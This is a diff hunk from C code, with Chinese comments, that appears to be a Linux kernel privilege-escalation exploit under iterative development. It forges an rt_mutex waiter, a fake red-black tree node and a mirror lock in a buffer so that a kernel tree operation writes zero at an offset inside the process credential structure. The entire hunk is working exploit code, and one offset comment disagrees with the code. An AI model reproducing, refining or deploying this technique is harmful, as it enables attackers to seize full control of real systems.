@@ -2412,28 +2412,33 @@ static void stamp_waiter(void)
                                   * waiter@buf+0x80 : pc/right/left/task/lock/prio */
         uint64_t _bufa = g_stack_base + 0x3c60UL;
         uint64_t _Xa   = _bufa + 0x30UL;
-        uint64_t _lk   = _bufa;
-        uint64_t _pc4  = ((uint64_t)g_my_cred + 4ULL - 8ULL) | (getenv("G12_MC_BLACK") ? 1ULL : 0ULL);  /* A430: target = cred+4 */
-        *(uint64_t *)(buf + 0x00) = 0;          /* wait_lock */
-        *(uint64_t *)(buf + 0x10) = _Xa;        /* waiters.rb_root */
-        *(uint64_t *)(buf + 0x18) = _Xa;        /* waiters.rb_leftmost */
-        *(uint64_t *)(buf + 0x20) = 0;          /* owner = 0 (A427) */
-        *(uint64_t *)(buf + 0x30) = 0;          /* X.tree_entry.pc */
+        uint64_t _lk   = _bufa + 0xD8UL;   /* ★A437: mirror 放在 waiter(0x80..0xD0) 之后，避开 family@0x08 与 waiter 字段 */
+        uint64_t _pc4  = ((uint64_t)g_my_cred + 4ULL - 8ULL) | (getenv("G12_MC_BLACK") ? 1ULL : 0ULL);
+        /* ---- mirror @ buf+0xB0：真实偏移（A437，QEMU ptype 实测）
+         *   wait_lock@+0x00  rb_root.rb_node@+0x08  rb_leftmost@+0x10  owner@+0x18 */
+        *(uint64_t *)(buf + 0xD8) = 0;          /* wait_lock */
+        *(uint64_t *)(buf + 0xE0) = _Xa;        /* waiters.rb_root.rb_node = X */
+        *(uint64_t *)(buf + 0xE8) = _Xa;        /* waiters.rb_leftmost    = X */
+        *(uint64_t *)(buf + 0xF0) = 0;          /* owner = 0 */
+        /* ---- 假节点 X @ buf+0x30 ---- */
+        *(uint64_t *)(buf + 0x30) = 0;          /* X.tree.pc */
         *(uint64_t *)(buf + 0x38) = 0;          /* X.rb_right */
         *(uint64_t *)(buf + 0x40) = 0;          /* X.rb_left */
-        *(uint64_t *)(buf + 0x68) = _lk;        /* X.lock */
-        *(uint32_t *)(buf + 0x70) = 200;        /* X.prio > waiter(110) */
+        *(uint64_t *)(buf + 0x60) = (uint64_t)g_task;   /* X.task */
+        *(uint64_t *)(buf + 0x68) = _lk;        /* X.lock = mirror */
+        *(uint32_t *)(buf + 0x70) = 200;        /* X.prio > waiter(110) ⇒ less=true ⇒ requeue=1 */
         *(uint64_t *)(buf + 0x78) = 0;          /* X.deadline */
-        /* ★A430: waiter 后移到 buf+0x90，family@0x88 落在 waiter-0x08，不再覆盖 rb_right */
-        *(uint64_t *)(buf + 0x80) = _pc4;       /* waiter.tree.pc */
-        *(uint64_t *)(buf + 0x88) = 0;          /* waiter.tree.rb_right = 0 ⇒ 写 0 */
-        *(uint64_t *)(buf + 0x90) = 0;          /* waiter.tree.rb_left = 0 */
-        *(uint64_t *)(buf + 0x98) = 0;          /* waiter.pi_tree.pc */
-        *(uint64_t *)(buf + 0xb0) = 0;
-        *(uint64_t *)(buf + 0xb8) = 0;
-        *(uint64_t *)(buf + 0xb0) = (uint64_t)g_task;   /* waiter.task */
-        *(uint64_t *)(buf + 0xb8) = _lk;        /* waiter.lock */
-        *(uint32_t *)(buf + 0xc0) = 110;        /* waiter.prio */
+        /* ---- waiter @ buf+0x80 ---- */
+        *(uint64_t *)(buf + 0x80) = _pc4;       /* tree.pc = (cred+4-8)|RED */
+        *(uint64_t *)(buf + 0x88) = 0;          /* rb_right = 0 ⇒ 写 0（同时是 gf_fmode=0） */
+        *(uint64_t *)(buf + 0x90) = 0;          /* rb_left  = 0 */
+        *(uint64_t *)(buf + 0x98) = 0;          /* pi_tree.pc */
+        *(uint64_t *)(buf + 0xA0) = 0;
+        *(uint64_t *)(buf + 0xA8) = 0;
+        *(uint64_t *)(buf + 0x80 + 0x30) = (uint64_t)g_task;   /* waiter.task */
+        *(uint64_t *)(buf + 0x80 + 0x38) = _lk;                /* waiter.lock = mirror */
+        *(uint32_t *)(buf + 0x80 + 0x40) = 110;                /* waiter.prio */
+        *(uint64_t *)(buf + 0x80 + 0x48) = 0;                  /* waiter.deadline */
         *(uint64_t *)(buf + 0xc8) = 0;          /* deadline */
     }
 
